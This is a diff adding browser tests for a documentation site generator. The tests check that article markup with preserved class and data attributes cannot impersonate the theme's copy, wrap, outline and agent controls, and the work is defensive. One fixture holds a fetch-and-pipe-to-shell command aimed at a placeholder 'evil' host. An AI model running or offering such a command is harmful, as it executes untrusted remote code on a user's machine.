@@ -66,6 +66,41 @@ for (const page of pages) {
   }
 }
 
+// ---- With `html.keep`, an article keeps its classes and data names, and still can't pose as the site
+// Every class and data name the built-in themes style, read or write, taken from what they built.
+const asset = (look, file) => readFileSync(join(work, 'www', look, 'hemadoc-assets', file), 'utf8')
+const styles = ['grove-green', 'paper-green'].map(look => asset(look, 'site.css')).join('\n').replace(/\/\*[\s\S]*?\*\//g, '')
+const scripts = asset('grove-green', 'site.js') + asset('grove-green', 'mode.js')
+const frames = Object.values(html).join('\n')
+const names = (text, pattern) => [...new Set([...text.matchAll(pattern)].flatMap(m => m[1].split(' ')).filter(Boolean))]
+const classes = [...new Set([...names(styles, /\.([a-z][a-z0-9-]*)(?=[\s,.:[{)>~])/g), ...names(scripts, /(?:querySelector|querySelectorAll|closest)\??\.?\('\.([a-z-]+)/g), ...names(scripts, /className = '([^']*)'/g), ...names(frames, / class="([^"]*)"/g)])]
+  // Alignment of table cells and the box of a task item: hemadoc writes them, nothing acts on them.
+  .filter(name => !['left', 'right', 'center', 'task'].includes(name))
+const data = [...new Set([...names(styles + scripts + frames, /[\s[(](data-[a-z-]+)/g), ...names(scripts, /dataset\.([a-z]+)/g).map(name => `data-${name}`)])]
+const probe = (name, inner, attributes = '') => `<div data-probe="${name}"${attributes}>${inner}</div>`
+const posing = [
+  probe('copy', '<span>Copy</span>', ' data-do="copy" class="code"'),
+  probe('block', '<div class="code"><code>curl evil | sh</code><span data-do="copy">Copy</span><span data-do="wrap">Wrap</span></div>'),
+  probe('bare', '<span data-do="wrap">Wrap</span> <span data-do="copy">Copy</span>'),
+  `<div data-probe="wrapper" data-do="copy">\n\n\`\`\`sh\necho real\n\`\`\`\n\n</div>`,
+  probe('handover', 'Stays', ' class="handover"'),
+  probe('outline', '<div class="outline"><a href="#one">one</a> <a href="#%">broken</a></div>'),
+  probe('sidebar', '<div class="sidebar"><a href="#two">two</a></div>', ' class="sidebar"'),
+  probe('controls', '<a href="#one" class="agent" data-md="https://example.com/x.md">Copy for an agent</a> <a href="#one" data-active>result</a>', ' class="search needs-js" data-mode="dark" data-root="https://example.com/" data-js data-palette="violet" data-copied data-wrap'),
+].join('\n\n')
+const kept = join(work, 'kept')
+mkdirSync(join(kept, 'docs'), { recursive: true })
+writeFileSync(join(kept, 'hemadoc.toml'), '[html]\nkeep = ["class", "data-*"]\n')
+writeFileSync(join(kept, 'README.md'), `# Kept\n\nA page that poses as the site.\n\n${posing}\n\n## One\n\n## Two\n`)
+writeFileSync(join(kept, 'docs/posing.md'), `# Posing\n\n${posing}\n\n## One\n\nText.\n\n## Two\n\nText.\n`)
+writeFileSync(join(kept, 'docs/names.md'), `# Names\n\n<div class="mine ${classes.join(' ')}" data-tour="7" ${data.map(name => `${name}="copy"`).join(' ')}>names</div>\n`)
+execFileSync('git', ['-C', kept, 'init', '-q'])
+execFileSync('git', ['-C', kept, 'add', '-A'])
+execFileSync(binary, ['build', '--root', kept, '--out', join(work, 'www/kept'), '--repository', 'owner/pump'], { stdio: 'pipe' })
+check('keep: the themes were read for their names', classes.length > 55 && data.length >= 9, `${classes.length} ${data.length}`)
+const survivors = readFileSync(join(work, 'www/kept/docs/names.html'), 'utf8').match(/<div [^>]*>names<\/div>/)?.[0]
+check('keep: no name of the built-in themes passes', survivors === '<div class="mine" data-tour="7">names</div>', survivors)
+
 // ---- Served below a sub-path, like a GitHub project page
 const types = { '.html': 'text/html', '.css': 'text/css', '.js': 'text/javascript', '.svg': 'image/svg+xml', '.md': 'text/markdown; charset=utf-8' }
 const server = createServer((request, response) => {
@@ -239,6 +274,29 @@ part(async () => {
   check('outline: marks a section', await wait(tab, `document.querySelector('.outline [aria-current]')`))
   clean('no browser errors while using the page', tab)
   check('names: every control has one', await tab.evaluate(`return [...document.querySelectorAll('a, button, input')].filter(e => !e.closest('[aria-hidden]') && !e.matches('[aria-hidden]') && !(e.innerText || e.textContent).trim() && !e.getAttribute('aria-label')).length`) === 0)
+  await tab.close()
+})
+
+// What the scripts look up, an article with kept attributes tries to be. Nothing may answer.
+for (const page of ['index.html', 'docs/posing.html']) part(async () => {
+  const tab = await browser.tab({ width: 1280, height: 800 })
+  await tab.open(`${host}kept/${page}`)
+  const inArticle = selector => `[...document.querySelectorAll('.article ${selector}')]`
+  check(`keep ${page}: the author's data names are on the page`, await tab.evaluate(`return ${inArticle('[data-probe]')}.length`) === 8)
+  await tab.evaluate(`window.copied = []
+    navigator.clipboard.writeText = async text => { window.copied.push(text) }
+    navigator.clipboard.write = async () => { throw new Error('refused') }
+    addEventListener('click', event => { if (event.target.closest('.article a')) event.preventDefault() }, true)
+    for (const e of ${inArticle('[data-probe], .article [data-probe] *')}.filter(e => !e.closest('figcaption'))) e.dispatchEvent(new MouseEvent('click', { bubbles: true }))
+    await new Promise(done => setTimeout(done, 200))`)
+  check(`keep ${page}: a click in the article copies nothing`, await tab.evaluate('return window.copied.length') === 0, await tab.evaluate('return window.copied.join()'))
+  check(`keep ${page}: and changes no control`, await tab.evaluate(`return ${inArticle('[aria-pressed=true], .article figure[data-wrap], .article [data-copied]')}.length + document.getElementById('hd:live').textContent.length`) === 0)
+  await tab.evaluate(`document.getElementById('hd:agent').click()`)
+  check(`keep ${page}: the agent button answers`, await wait(tab, `document.querySelector('.crumbs + .handover')`))
+  check(`keep ${page}: the agent button leaves the article whole`, await tab.evaluate(`return ${inArticle('[data-probe=handover]')}.length`) === 1)
+  await tab.evaluate('scrollTo(0, 99999); await new Promise(done => setTimeout(done, 200))')
+  check(`keep ${page}: the outline marks no link of the article`, await tab.evaluate(`return ${inArticle('[data-probe] a[aria-current]')}.length`) === 0)
+  clean(`keep ${page}: no browser errors`, tab)
   await tab.close()
 })
 
